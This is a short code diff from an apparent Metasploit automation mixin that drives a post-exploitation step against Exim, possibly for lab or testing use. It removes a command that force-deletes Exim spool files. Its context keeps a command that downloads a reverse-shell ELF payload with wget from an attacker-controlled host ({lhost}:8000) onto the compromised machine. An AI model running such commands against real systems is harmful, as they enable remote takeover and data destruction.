@@ -176,12 +176,6 @@ class MsfModuleMixin:
         payload_file = 'pe_exim_' + uuid.uuid4().hex[:12]
         payload_path = '/tmp/' + payload_file
 
-        # Flush frozen messages from previous attempts so the queue doesn't clog.
-        self.run_shell_command(
-            session_id,
-            'rm -rf /var/spool/exim-cve/input/* /var/spool/exim-cve/msglog/* 2>/dev/null; echo FLUSH_OK',
-        )
-
         dl = self.run_shell_command(
             session_id,
             'wget -q http://{lhost}:8000/linux_x64_reverse_shell_{port}.elf '
